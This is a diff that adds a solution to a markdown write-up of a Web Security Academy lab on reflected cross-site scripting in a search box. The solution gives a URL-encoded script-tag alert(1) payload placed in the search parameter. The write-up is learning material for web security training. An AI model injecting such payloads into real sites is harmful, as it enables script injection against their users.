@@ -12,6 +12,14 @@ vulnerability in the search
 <br>functionality.
 <br>To solve the lab, perform a cross-site scripting attack that calls the `alert` function.***
 
+When clicking on *Search* we notice we have a `?search=` parameter.<br>
+So by encapsulating `alert(1)` within script tags we pass the lab.
+
+- Url encoded, has been the default in the browser.
+    ```
+    https://uuid.web-security-academy.net/?search=%3Cscript%3Ealert(1)%3C/script%3E
+    ```
+
 </details>
 
 ## PRACTITIONER
